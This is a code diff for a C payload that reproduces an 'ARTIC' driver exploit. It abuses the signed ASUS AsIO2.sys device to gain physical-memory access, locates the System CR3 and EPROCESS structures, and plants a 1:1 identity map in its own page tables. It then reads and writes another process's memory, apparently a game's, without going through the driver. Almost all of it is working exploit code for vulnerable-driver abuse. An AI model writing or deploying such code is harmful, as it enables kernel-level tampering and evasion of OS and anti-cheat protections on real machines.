@@ -8,18 +8,14 @@
  * Reproduces the observed ARTIC payload behavior:
  *   1. Named mutex "Local\IgniteRobRunPhysicalMap" — STATUS_OBJECT_NAME_
  *      COLLISION (183) treated as "already running" (cf. sub_1800551E8).
- *   2. Opens \??\Asusgio2 (the signed ASUS AsIO2.sys device).
- *   3. Bootstraps kernel state with physical reads (temp map cycles):
- *      structural scan for the System EPROCESS (pid 4 + "System" name +
- *      kernel-VA links at the offsets verified for build 26200.9974), the
- *      candidate DTB validated by walking ntoskrnl to its MZ, and the live
- *      PsInitialSystemProcess pointer required to resolve back to the
- *      candidate's own physical position. Then walks ActiveProcessLinks to
- *      find the host (by pid) and the target process, recording
+ *   2. Uses a duplicated \??\Asusgio2 handle (the signed ASUS AsIO2.sys device).
+ *   3. Bootstraps kernel state with ARTIC's low-stub [0, 0x90000) System-CR3
+ *      discovery, validates PsInitialSystemProcess and System's DTB, then walks
+ *      ActiveProcessLinks for the host (by pid) and target (by name), recording
  *      EPROCESS/base/CR3 like the recovered global record.
  *   4. Installs a 1:1 physical-memory identity window into its own page
  *      tables (free PML4 slot <- PML4E 0x17, 256 PDPTEs (j<<30)|0x87 at
- *      physical 0x17000), then reads/writes physical memory with no IOCTL.
+ *      physical 0), then reads/writes physical memory with no IOCTL.
  *   5. Reads and writes the target's memory through the engine (CR3 walk +
  *      physical access) and reports everything in the params block.
  *
@@ -332,31 +328,27 @@ static u32 crc32_buf(const u8* p, u32 n) {
     return c ^ 0xFFFFFFFFu;
 }
 
-/* ---- kernel bootstrap (build-independent) ----
-   1. find a kernel-capable CR3 via the PML4 self-map (fixed index 0x1ED)
-   2. read PsInitialSystemProcess (kernel base + RVA from the loader)
-   3. derive the EPROCESS layout from the System object itself:
-      DTB offset (self-mapping qword), name offset ("System"), links offset
-      (neighbor must be a different process with a self-mapped DTB),
-      pid offset (u32 4 below the links offset)
-   4. walk ActiveProcessLinks for the host (pid) and the target (name) */
+/* ---- kernel bootstrap (ARTIC workflow) ----
+   1. scan the low stub [0, 0x90000) for the System CR3
+   2. validate PsInitialSystemProcess and System's DirectoryTableBase
+   3. walk ActiveProcessLinks for the host (pid) and target (name) */
 
 static u64 g_sys_eproc;   /* System EPROCESS kernel VA */
 static u64 g_ram_upper;
 static volatile robrun_params* g_prm;
 static u64 g_sys_cr3;     /* System DTB — translates all kernel VAs */
 
-/* EPROCESS field offsets verified against the live 10.0.26200.9974 build
-   (HvEprocessPoolScan.cs / HvKernelProcessName.cs from the lab hypervisor):
+/* EPROCESS field offsets verified against the live 10.0.26200.9974 build:
    DTB +0x28, pid +0x1D0, ActiveProcessLinks +0x1D8, ImageBase +0x2B0,
-   ImageFileName +0x338. */
+   ImageFileName +0x338, Peb +0x2E0 (ARTIC resolver case 2 = 736). */
 #define EPROC_DTB        0x28
 #define EPROC_PID        0x1D0
 #define EPROC_LINKS      0x1D8
 #define EPROC_IMAGEBASE  0x2B0
 #define EPROC_NAME       0x338
 #define EPROC_USERDTB    0x158
-#define EPROC_HEAD       0x348   /* covers ImageFileName + 8 */
+#define EPROC_PEB        0x2E0
+#define EPROC_HEAD       0x348   /* covers ImageFileName + 16 */
 
 static u64 g_ram_bases[64], g_ram_sizes[64];
 static int g_ram_count = 0;
@@ -404,15 +396,42 @@ static int walk_validated(engine_ctx* ctx, engine_ops* ops, u64 cr3, u64 va,
     return 1;
 }
 
-extern u32 g_off_dtb, g_off_pid, g_off_name;   /* defined by derive_layout */
+static int is_user_va(u64 v) {
+    return v >= 0x10000ull && v < 0x800000000000ull;
+}
+
+static int validate_target_image(engine_ctx* ctx, engine_ops* ops, u64 dtb,
+                                 const u8* eproc, u64* base_out, u64* peb_out) {
+    u64 base = 0, peb = 0, pa = 0;
+    mem_copy(&peb, eproc + EPROC_PEB, 8);
+    if (!is_user_va(peb) || (peb & 0xFFF) != 0)
+        return 0;
+
+    if (!walk_validated(ctx, ops, dtb, peb + 0x10, &pa) || pa == 0 ||
+        engine_phys_copy(ctx, ops, pa, &base, 8, 0) != ENGINE_OK ||
+        !is_user_va(base) || (base & 0xFFFF) != 0)
+        return 0;
+
+    u8 mz[2] = { 0, 0 };
+    if (!walk_validated(ctx, ops, dtb, base, &pa) || pa == 0 ||
+        engine_phys_copy(ctx, ops, pa, mz, 2, 0) != ENGINE_OK ||
+        mz[0] != 'M' || mz[1] != 'Z')
+        return 0;
+
+    if (base_out) *base_out = base;
+    if (peb_out) *peb_out = peb;
+    return 1;
+}
+
+extern u32 g_off_dtb, g_off_pid, g_off_name;   /* set from the recovered offsets */
 
 /* find the target EPROCESS by scanning physical RAM for its ImageFileName
    + pid (no process-list walk needed — session isolation immune). Returns
    the DirectoryTableBase, and the EPROCESS physical page via out_page. */
 static u64 find_target_eprocess_direct(engine_ctx* ctx, engine_ops* ops,
                                        u64 nt_base, const wchar_t* wname,
-                                       u32 tgt_pid, u64 marker_va,
-                                       u64* out_eproc_phys) {
+                                       u32 tgt_pid, u64* out_eproc_phys,
+                                       u64* out_base, u64* out_peb) {
     #define SCAN_SPAN 0x100000ull
     #define SCAN_MAX_RANGES 64
     __declspec(align(64)) static u8 span[SCAN_SPAN];
@@ -461,8 +480,6 @@ static u64 find_target_eprocess_direct(engine_ctx* ctx, engine_ops* ops,
         want[want_len] = (char)wname[want_len];
     want[want_len] = 0;
 
-    u64 m_idx = (marker_va >> 39) & 0x1FF;
-
     for (int pass = 0; pass < 2; pass++) {
         if (pass == 1) {
             u64 top = g_ram_upper;
@@ -495,8 +512,8 @@ static u64 find_target_eprocess_direct(engine_ctx* ctx, engine_ops* ops,
                     if (dtb == 0 || (dtb & 0xFFF) != 0 || (dtb >> 52) != 0)
                         continue;
                     dtb &= ROBRUN_PAGE_MASK;
-                    /* liveness + truth: the kernel-image entry must exist and
-                       the marker page must be mapped through THIS dtb */
+                    /* liveness: the kernel-image entry must exist, and the
+                       target's PEB and main image must resolve through this DTB */
                     u64 live = 0;
                     if (engine_phys_copy(ctx, ops, dtb + 0xFF8, &live, 8, 0)
                         != ENGINE_OK || live == 0)
@@ -508,19 +525,12 @@ static u64 find_target_eprocess_direct(engine_ctx* ctx, engine_ops* ops,
                     if (engine_phys_copy(ctx, ops, pa2, mz, 2, 0) != ENGINE_OK ||
                         mz[0] != 'M' || mz[1] != 'Z')
                         continue;
-                    /* decisive: this DTB must translate the marker VA to
-                       the page that holds our planted pattern bytes */
-                    if (!walk_validated(ctx, ops, dtb, marker_va, &pa2) ||
-                        pa2 == 0)
-                        continue;
-                    u8 mk[4] = { 0, 0, 0, 0 };
-                    if (engine_phys_copy(ctx, ops, pa2 + (marker_va & 0xFFF),
-                                         mk, 4, 0) != ENGINE_OK)
-                        continue;
-                    if (mk[0] != 'A' || mk[1] != 'B' || mk[2] != 'C' ||
-                        mk[3] != 'D')
+                    u64 base = 0, peb = 0;
+                    if (!validate_target_image(ctx, ops, dtb, q, &base, &peb))
                         continue;
                     if (out_eproc_phys) *out_eproc_phys = pa + off;
+                    if (out_base) *out_base = base;
+                    if (out_peb) *out_peb = peb;
                     return dtb;
                 }
                 pa += cur;
@@ -641,30 +651,12 @@ static int discover_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
     return 0;
 }
 
-/* ---- V3 bootstrap: the boot page tables live at low physical RAM
-   (the System CR3 = 0x1AE000-class on every observed boot). Scan
-   [0x100000, 0x200000) for a page whose tables translate ntoskrnl to an
-   MZ image — that page is a working kernel CR3. Through it, read
-   MmPhysicalMemoryBlock (nt + psi_rva + 0xD8 on 26200/26300) and return
-   the true per-boot RAM runs. */
-static u64 find_boot_cr3(engine_ctx* ctx, engine_ops* ops, u64 nt_base) {
-    for (u64 page = 0x100000; page < 0x200000; page += 0x1000) {
-        u64 pa2 = 0;
-        if (!walk_validated(ctx, ops, page, nt_base, &pa2) || pa2 == 0)
-            continue;
-        u8 mz[2] = { 0, 0 };
-        if (engine_phys_copy(ctx, ops, pa2, mz, 2, 0) != ENGINE_OK)
-            continue;
-        if (mz[0] == 'M' && mz[1] == 'Z')
-            return page;
-    }
-    return 0;
-}
-
+/* Read MmPhysicalMemoryBlock through the System CR3 found in the low stub
+   (nt + psi_rva + 0xD8 on 26200/26300) and return the per-boot RAM runs. */
 static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
                             u32 psi_rva, u64 ram_upper,
                             u64* bases, u64* sizes, int max_ranges) {
-    u64 cr3 = find_boot_cr3(ctx, ops, nt_base);
+    u64 cr3 = g_sys_cr3;
     if (g_prm) g_prm->out_dbg[46] = (u8)(cr3 ? 1 : 0);
     if (!cr3) return 0;
     /* MmPhysicalMemoryBlock pointer: psi_rva + 0xD8 (26200 + 26300 verified) */
@@ -700,6 +692,76 @@ static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
     return n;
 }
 
+static u64 validate_system_cr3_candidate(engine_ctx* ctx, engine_ops* ops,
+                                         u64 nt_base, u32 psi_rva, u64 cr3) {
+    if (cr3 == 0 || (cr3 & 0xFFFFFF0000000FFFull) != 0 ||
+        (ctx->phys_upper && cr3 >= ctx->phys_upper))
+        return 0;
+
+    u64 pa = 0;
+    u8 mz[2] = { 0, 0 };
+    if (!walk_validated(ctx, ops, cr3, nt_base, &pa) || pa == 0 ||
+        engine_phys_copy(ctx, ops, pa, mz, 2, 0) != ENGINE_OK ||
+        mz[0] != 'M' || mz[1] != 'Z')
+        return 0;
+
+    u64 sys_eproc = 0, sys_dtb = 0;
+    if (!read_kernel_va(ctx, ops, cr3, nt_base + psi_rva,
+                        &sys_eproc, 8) || !is_kernel_va(sys_eproc) ||
+        !read_kernel_va(ctx, ops, cr3, sys_eproc + EPROC_DTB,
+                        &sys_dtb, 8) || (sys_dtb & ROBRUN_PAGE_MASK) != cr3)
+        return 0;
+
+    u32 pid = 0;
+    char name[8];
+    static const char system_name[8] = { 'S','y','s','t','e','m',0,0 };
+    if (!read_kernel_va(ctx, ops, cr3, sys_eproc + EPROC_PID, &pid, 4) ||
+        pid != 4 ||
+        !read_kernel_va(ctx, ops, cr3, sys_eproc + EPROC_NAME, name, 8) ||
+        mem_cmp(name, system_name, 8) != 0)
+        return 0;
+
+    g_sys_eproc = sys_eproc;
+    return cr3;
+}
+
+static u64 find_system_cr3_low_stub(engine_ctx* ctx, engine_ops* ops,
+                                    u64 nt_base, u32 psi_rva) {
+    __declspec(align(64)) static u8 stub[0x90000];
+    if (engine_phys_copy(ctx, ops, 0, stub, sizeof(stub), 0) != ENGINE_OK)
+        return 0;
+
+    /* PROCESSOR_START_BLOCK: page-start JMP plus kernel processor-state VA. */
+    int found_stub = 0;
+    for (u64 off = 0; off + 0xA8 <= sizeof(stub); off += 0x1000) {
+        u64 jmp = 0, state = 0, cr3 = 0;
+        mem_copy(&jmp, stub + off, 8);
+        mem_copy(&state, stub + off + 0x70, 8);
+        if ((jmp & 0xFFFFFFFFFFFF00FFull) != 0x00000001000600E9ull ||
+            (state & 0xFFFFF80000000000ull) != 0xFFFFF80000000000ull)
+            continue;
+
+        found_stub = 1;
+        mem_copy(&cr3, stub + off + 0xA0, 8);
+        u64 valid = validate_system_cr3_candidate(ctx, ops, nt_base,
+                                                  psi_rva, cr3);
+        if (valid)
+            return valid;
+    }
+    if (found_stub)
+        return 0;
+
+    for (u64 off = 0; off + 8 <= sizeof(stub); off += 8) {
+        u64 cr3 = 0;
+        mem_copy(&cr3, stub + off, 8);
+        u64 valid = validate_system_cr3_candidate(ctx, ops, nt_base,
+                                                  psi_rva, cr3);
+        if (valid)
+            return valid;
+    }
+    return 0;
+}
+
 /* ---- ARTIC-faithful System-EPROCESS bootstrap ----
    Scan the RAM ranges in large spans; every structural check runs inside
    the span buffer (zero extra IOCTLs). Only structural candidates get a
@@ -708,8 +770,8 @@ static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
 static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
                                 u64 nt_base, u32 psi_rva,
                                 const wchar_t* tgt_wname, u32 tgt_pid,
-                                u64 marker_va, u64* tgt_dtb_out,
-                                u64* tgt_eproc_phys_out) {
+                                u64* tgt_dtb_out, u64* tgt_eproc_phys_out,
+                                u64* tgt_base_out, u64* tgt_peb_out) {
     #define SCAN_SPAN 0x100000ull
     #define SCAN_MAX_RANGES 64
     __declspec(align(64)) static u8 span[SCAN_SPAN];
@@ -776,6 +838,49 @@ static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
                (page-crossing objects handled naturally inside the span) */
             for (u64 off = 0; off + EPROC_HEAD <= cur; off += 16) {
                 const u8* q = span + off;
+                /* target capture is independent of the System candidate below */
+                if (*tgt_dtb_out == 0 && tgt_wname[0]) {
+                    char wname[16];
+                    u64 wl = 0;
+                    for (; tgt_wname[wl] && wl < 15; wl++) {
+                        char c = (char)tgt_wname[wl];
+                        if (c >= 'A' && c <= 'Z') c = (char)(c + 32);
+                        wname[wl] = c;
+                    }
+                    wname[wl] = 0;
+                    int wok = 1;
+                    for (u64 c = 0; c <= wl; c++) {
+                        char got = q[EPROC_NAME + c];
+                        if (got >= 'A' && got <= 'Z') got = (char)(got + 32);
+                        if (got != wname[c]) { wok = 0; break; }
+                    }
+                    if (wok && (!tgt_pid ||
+                                *(const u32*)(q + EPROC_PID) == tgt_pid)) {
+                        u64 tdtb = *(const u64*)(q + EPROC_DTB);
+                        if (tdtb != 0 && (tdtb & 0xFFF) == 0 && (tdtb >> 52) == 0) {
+                            tdtb &= ROBRUN_PAGE_MASK;
+                            u64 live2 = 0, pa3 = 0;
+                            u8 mz3[2] = { 0, 0 };
+                            if (engine_phys_copy(ctx, ops, tdtb + 0xFF8, &live2, 8, 0)
+                                == ENGINE_OK && live2 != 0 &&
+                                walk_validated(ctx, ops, tdtb, nt_base, &pa3) &&
+                                pa3 != 0 &&
+                                engine_phys_copy(ctx, ops, pa3, mz3, 2, 0) == ENGINE_OK &&
+                                mz3[0] == 'M' && mz3[1] == 'Z') {
+                                u64 base = 0, peb = 0;
+                                if (validate_target_image(ctx, ops, tdtb, q,
+                                                          &base, &peb)) {
+                                    *tgt_dtb_out = tdtb;
+                                    if (tgt_eproc_phys_out) *tgt_eproc_phys_out = pa + off;
+                                    if (tgt_base_out) *tgt_base_out = base;
+                                    if (tgt_peb_out) *tgt_peb_out = peb;
+                                    if (g_prm)
+                                        g_prm->out_dbg[44] = 0xE2;
+                                }
+                            }
+                        }
+                    }
+                }
                 /* name "System" at +0x338 (rest of the 16-byte field zero) */
                 if (q[EPROC_NAME]     != 'S' || q[EPROC_NAME + 1] != 'y' ||
                     q[EPROC_NAME + 2] != 's' || q[EPROC_NAME + 3] != 't' ||
@@ -787,48 +892,6 @@ static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
                 u64 dtb = *(const u64*)(q + EPROC_DTB);
                 if (dtb == 0 || (dtb & 0xFFF) != 0 || (dtb >> 52) != 0)
                     continue;
-                /* target capture: the game's own EPROCESS page */
-                if (*tgt_dtb_out == 0 && tgt_wname[0]) {
-                    char wname[16];
-                    u64 wl = 0;
-                    for (; tgt_wname[wl] && wl < 15; wl++)
-                        wname[wl] = (char)tgt_wname[wl];
-                    wname[wl] = 0;
-                    int wok = 1;
-                    for (u64 c = 0; c <= wl; c++)
-                        if (q[EPROC_NAME + c] != wname[c]) { wok = 0; break; }
-                    if (wok && (!tgt_pid ||
-                                *(const u32*)(q + EPROC_PID) == tgt_pid)) {
-                        u64 tdtb = dtb & ROBRUN_PAGE_MASK;
-                        u64 live2 = 0;
-                        u64 pa3 = 0;
-                        u8 mz3[2] = { 0, 0 };
-                        u64 m_idx = (marker_va >> 39) & 0x1FF;
-                        u64 me2 = 0;
-                        if (engine_phys_copy(ctx, ops, tdtb + 0xFF8, &live2, 8, 0)
-                            == ENGINE_OK && live2 != 0 &&
-                            walk_validated(ctx, ops, tdtb, nt_base, &pa3) &&
-                            pa3 != 0 &&
-                            engine_phys_copy(ctx, ops, pa3, mz3, 2, 0) == ENGINE_OK &&
-                            mz3[0] == 'M' && mz3[1] == 'Z' &&
-                            engine_phys_copy(ctx, ops, tdtb + 8 * m_idx, &me2, 8, 0)
-                            == ENGINE_OK && (me2 & 1) != 0 &&
-                            walk_validated(ctx, ops, tdtb, marker_va, &pa3) &&
-                            pa3 != 0) {
-                            u8 mk[4] = { 0, 0, 0, 0 };
-                            if (engine_phys_copy(ctx, ops,
-                                                 pa3 + (marker_va & 0xFFF),
-                                                 mk, 4, 0) == ENGINE_OK &&
-                                mk[0] == 'A' && mk[1] == 'B' && mk[2] == 'C' &&
-                                mk[3] == 'D') {
-                                *tgt_dtb_out = tdtb;
-                                if (tgt_eproc_phys_out) *tgt_eproc_phys_out = pa + off;
-                                if (g_prm)
-                                    g_prm->out_dbg[44] = 0xE2;  /* target captured */
-                            }
-                        }
-                    }
-                }
                 u64 flink = *(const u64*)(q + EPROC_LINKS);
                 u64 blink = *(const u64*)(q + EPROC_LINKS + 8);
                 if (!is_kernel_va(flink) || !is_kernel_va(blink))
@@ -897,7 +960,7 @@ static u64 find_system_eprocess(engine_ctx* ctx, engine_ops* ops,
    ring1-amd is 26200, ENZO is 26300 — never trust fixed offsets) ---- */
 static u32 g_off_dtb, g_off_pid, g_off_links, g_off_name;
 static u64 nt_base_of_dtb;
-static u64 tgt_dtb_found, tgt_eproc_phys;
+static u64 tgt_dtb_found, tgt_eproc_phys, tgt_base_found, tgt_peb_found;
 static int derive_layout(engine_ctx* ctx, engine_ops* ops, u64 sys_va) {
     static u8 ebuf[0x800];
     if (g_prm) g_prm->out_dbg[34] = 10;
@@ -986,9 +1049,9 @@ static int derive_layout(engine_ctx* ctx, engine_ops* ops, u64 sys_va) {
    name). Returns bit 1 = host found, bit 2 = target found. */
 static int walk_processes(engine_ctx* ctx, engine_ops* ops,
                           u32 host_pid, u32 tgt_pid, const wchar_t* wname,
-                          u64 marker_va,
                           u64* host_eproc, u64* host_dtb,
-                          u64* tgt_eproc, u64* tgt_dtb, u64* tgt_base) {
+                          u64* tgt_eproc, u64* tgt_dtb, u64* tgt_base,
+                          u64* tgt_peb) {
     char want[32];
     u64 want_len = 0;
     for (; wname[want_len] && want_len < 15; want_len++) {
@@ -1084,25 +1147,17 @@ static int walk_processes(engine_ctx* ctx, engine_ops* ops,
             }
             if (ok && tgt_pid != 0 && pid != tgt_pid)
                 ok = 0;   /* same name, wrong instance */
-            if (ok) {
-                /* the target must actually hold the marker: its PML4E for
-                   the marker VA must be present (a mid-teardown instance
-                   still lists but its user tables are already gone) */
-                u64 m_idx = (marker_va >> 39) & 0x1FF;
-                u64 m_e = 0;
-                if (engine_phys_copy(ctx, ops,
-                                     (dtb & ROBRUN_PAGE_MASK) + 8 * m_idx,
-                                     &m_e, 8, 0) != ENGINE_OK || (m_e & 1) == 0) {
-                    if (g_prm)
-                        mem_copy((u8*)g_prm->out_pattern + 8, &eproc, 8);
-                    continue;   /* keep walking for a live instance */
-                }
+            u64 base = 0, peb = 0;
+            if (ok && !validate_target_image(ctx, ops, dtb, head, &base, &peb)) {
+                if (g_prm)
+                    mem_copy((u8*)g_prm->out_pattern + 8, &eproc, 8);
+                continue;
             }
             if (ok) {
-                u64 base; mem_copy(&base, head + EPROC_IMAGEBASE, 8);
                 if (tgt_eproc) *tgt_eproc = eproc;
                 if (tgt_dtb) *tgt_dtb = dtb & ROBRUN_PAGE_MASK;
                 if (tgt_base) *tgt_base = base;
+                if (tgt_peb) *tgt_peb = peb;
                 have_tgt = 1;
             }
         }
@@ -1231,8 +1286,11 @@ static void payload_body(robrun_params* prm) {
     }
     prm->out_status = 110;
 
-    /* 3. open \??\Asusgio2 (captured: GENERIC_READ|WRITE|SYNCHRONIZE) */
-    {
+    /* 3. use the loader-duplicated device handle; legacy params may still
+       require a local open (GENERIC_READ|WRITE|SYNCHRONIZE) */
+    if (prm->device_handle) {
+        g_device = prm->device_handle;
+    } else {
         static const u16 dev[] = { '\\','?','?','\\','A','s','u','s','g','i','o','2', 0 };
         UNICODE_STRING64 un;
         mem_set(&un, 0, sizeof(un));
@@ -1272,10 +1330,8 @@ static void payload_body(robrun_params* prm) {
         return;
     }
 
-    /* 4a. ZERO-IOCTL identity window (ARTIC's 1 GiB-page window equivalent:
-       one persistent 256 GiB \Device\PhysicalMemory view at PA 0 — the
-       PTE-surgery variant is defeated by the driver's PAGE_NOCACHE views).
-       Every later access — scan, walks, marker I/O — is a plain memcpy. */
+    /* 4a. Bootstrap through a temporary section window. Once the host CR3 is
+       known, this is replaced by ARTIC's VAD-free 1 GiB-page identity map. */
     {
         u64 win = g_ram_upper;
         if (win > 0x200000000ull) win = 0x200000000ull;   /* cap: 8 GiB view
@@ -1288,8 +1344,20 @@ static void payload_body(robrun_params* prm) {
     prm->out_identity_va = g_ctx.identity_va;
     prm->out_status = 124;
 
+    /* 4b. ARTIC low-stub bootstrap: find the System CR3 in [0, 0x90000). */
+    g_sys_cr3 = find_system_cr3_low_stub(&g_ctx, &g_ops,
+                                         prm->nt_base, prm->psi_rva);
+    if (!g_sys_cr3 || !g_sys_eproc) {
+        payload_fail(prm, ROBRUN_STATUS_NO_SELF);
+        return;
+    }
+    g_off_dtb = EPROC_DTB;
+    g_off_pid = EPROC_PID;
+    g_off_links = EPROC_LINKS;
+    g_off_name = EPROC_NAME;
+    prm->out_status = 130;
+
     {
-        /* V3: the true per-boot RAM runs via the boot CR3 + MmPhysicalMemoryBlock */
         static u64 rb[32], rs[32];
         int nr = get_true_mm_runs(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva,
                                   prm->ram_upper, rb, rs, 32);
@@ -1303,62 +1371,50 @@ static void payload_body(robrun_params* prm) {
             }
         }
     }
-    {
-        u64 t_dtb = 0, t_phys = 0;
-        g_sys_cr3 = find_system_eprocess(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva,
-                                         prm->target_name, prm->target_pid,
-                                         prm->marker_va, &t_dtb, &t_phys);
-        if (!g_sys_cr3 || !g_sys_eproc) { payload_fail(prm, ROBRUN_STATUS_NO_SELF); return; }
-        tgt_dtb_found = t_dtb;
-        tgt_eproc_phys = t_phys;
-    }
-    prm->out_status = 130;
-    nt_base_of_dtb = prm->nt_base;
-    if (!derive_layout(&g_ctx, &g_ops, g_sys_eproc)) {
+    prm->out_status = 140;
+
+    /* 5. find the host by pid and the target through ActiveProcessLinks */
+    u64 self_dtb = 0, self_eproc = 0;
+    u64 tgt_dtb = 0, tgt_eproc = 0, tgt_base = 0, tgt_peb = 0;
+    int processes = walk_processes(&g_ctx, &g_ops, prm->host_pid,
+                                   prm->target_pid, prm->target_name,
+                                   &self_eproc, &self_dtb,
+                                   &tgt_eproc, &tgt_dtb, &tgt_base, &tgt_peb);
+    if (!(processes & 1) || !self_dtb) {
         payload_fail(prm, ROBRUN_STATUS_NO_SELF);
         return;
     }
-    prm->out_status = 140;
-
-    /* 5. the target came from the unified scan */
-    u64 self_dtb = 0, self_eproc = 0;
-    u64 tgt_dtb = tgt_dtb_found, tgt_eproc = 0, tgt_base = 0;
-    if (!tgt_dtb) { payload_fail(prm, ROBRUN_STATUS_NO_TARGET); return; }
-    tgt_eproc = tgt_eproc_phys | 0xFFFF000000000000ull;
+    if (!(processes & 2) || !tgt_dtb) {
+        payload_fail(prm, ROBRUN_STATUS_NO_TARGET);
+        return;
+    }
+    if (tgt_peb) {
+        prm->reserved4 = (u32)tgt_peb;
+        prm->reserved3 = (u32)(tgt_peb >> 32);
+    }
     prm->out_status = 150;
     g_tgt_cr3 = tgt_dtb;
-    /* own page tables known now: prime the context-level PML4 cache */
-    g_ctx.pml4_base2 = self_dtb;
-    engine_phys_copy(&g_ctx, &g_ops, self_dtb, g_ctx.cached_pml4, 0x1000, 0);
+    /* ARTIC's context-level PML4 cache belongs to the current target. */
+    g_ctx.pml4_base2 = tgt_dtb;
+    if (engine_phys_copy(&g_ctx, &g_ops, tgt_dtb,
+                         g_ctx.cached_pml4, 0x1000, 0) != ENGINE_OK) {
+        payload_fail(prm, ROBRUN_STATUS_READ_FAIL);
+        return;
+    }
     g_ctx.generation++;
 
-    /* 5a. per-boot physical memory ranges: locate MmPhysicalMemoryBlock in
-       ntoskrnl's data (validated against installed RAM) and adopt them as
-       the engine's range guard; log them so layout drift is visible */
-    {
-        static u64 rb[32], rs[32];
-        int nr = 0;
-        if (discover_mm_runs(&g_ctx, &g_ops, prm->nt_base, prm->ram_upper,
-                             rb, rs, &nr) && nr > 0) {
-            g_ctx.range_count = 0;
-            for (int i = 0; i < nr && i < ENGINE_MAX_RANGES; i++) {
-                g_ctx.ranges[g_ctx.range_count].base = rb[i];
-                g_ctx.ranges[g_ctx.range_count].size = rs[i];
-                g_ctx.range_count++;
-            }
-            if (g_prm) {
-                u32 n = (u32)nr;
-                mem_copy((u8*)g_prm->out_pattern + 20, &n, 4);
-                u64 top = 0;
-                for (int i = 0; i < nr; i++)
-                    if (rb[i] + rs[i] > top) top = rb[i] + rs[i];
-                mem_copy((u8*)g_prm->out_pattern + 24, &top, 8);
-                g_prm->out_pattern[23] = 0x77;   /* runtime ranges adopted */
-            }
-        } else if (g_prm) {
-            g_prm->out_pattern[23] = 0x55;       /* discovery failed: keep hints */
-        }
+    u64 bootstrap_va = g_ctx.identity_va;
+    u64 bootstrap_handle = g_ctx.identity_handle;
+    u64 bootstrap_object = g_ctx.identity_object;
+    if (engine_install_identity_page_map(&g_ctx, &g_ops, self_dtb) != ENGINE_OK) {
+        g_ops.unmap(g_ops.user, bootstrap_handle, bootstrap_va, bootstrap_object);
+        p_NtClose(g_device);
+        g_device = 0;
+        payload_fail(prm, ROBRUN_STATUS_NO_IDENTITY);
+        return;
     }
+    prm->out_identity_va = g_ctx.identity_va;
+
     g_marker_va = prm->marker_va;
     g_marker_size = prm->marker_size;
     g_write_tick = prm->write_tick;
@@ -1382,10 +1438,18 @@ static void payload_body(robrun_params* prm) {
         mem_copy((u8*)prm->out_written, &t0, 8);
         mem_copy((u8*)prm->out_written + 8, &w0, 8);
         if (t0 == 0 || w0 != t0) {
-            payload_fail(prm, ROBRUN_STATUS_READ_FAIL);   /* window bad */
+            g_ops.unmap(g_ops.user, bootstrap_handle, bootstrap_va, bootstrap_object);
+            p_NtClose(g_device);
+            g_device = 0;
+            g_ctx.device = (u64)-1;
+            payload_fail(prm, ROBRUN_STATUS_READ_FAIL);
             return;
         }
     }
+    g_ops.unmap(g_ops.user, bootstrap_handle, bootstrap_va, bootstrap_object);
+    p_NtClose(g_device);
+    g_device = 0;
+    g_ctx.device = (u64)-1;
 
     /* 7. read the planted pattern from the target */
     engine_cache_init(&g_cache);
@@ -1394,8 +1458,9 @@ static void payload_body(robrun_params* prm) {
 
     mem_set(pattern, 0, sizeof(pattern));
     {
-        int rc = ENGINE_ERR_NOTPRES;
-        for (int attempt = 0; attempt < 5 && rc != ENGINE_OK; attempt++) {
+        int have_marker = prm->marker_va != 0 && prm->marker_size != 0;
+        int rc = have_marker ? ENGINE_ERR_NOTPRES : ENGINE_OK;
+        for (int attempt = 0; have_marker && attempt < 5 && rc != ENGINE_OK; attempt++) {
             u64 mpa = 0;
             int wv = walk_validated(&g_ctx, &g_ops, tgt_dtb, prm->marker_va, &mpa);
             if (g_prm) {
@@ -1448,12 +1513,16 @@ static void payload_body(robrun_params* prm) {
             return;
         }
     }
-    mem_copy(prm->out_pattern, pattern, 64);
-    prm->out_read_crc = crc32_buf(pattern, prm->marker_size);
+    if (prm->marker_va && prm->marker_size) {
+        mem_copy(prm->out_pattern, pattern, 64);
+        prm->out_read_crc = crc32_buf(pattern, prm->marker_size);
+    } else {
+        prm->out_read_crc = 0;
+    }
     prm->out_status = 170;
 
     /* 8. write demo: tick repeated across the marker buffer */
-    if (prm->flags & 1) {
+    if ((prm->flags & 1) && prm->marker_va && prm->marker_size) {
         mem_set(written, 0, sizeof(written));
         for (u32 i = 0; i < prm->marker_size && i < 64; i += 8)
             mem_copy(written + i, &prm->write_tick, 8);
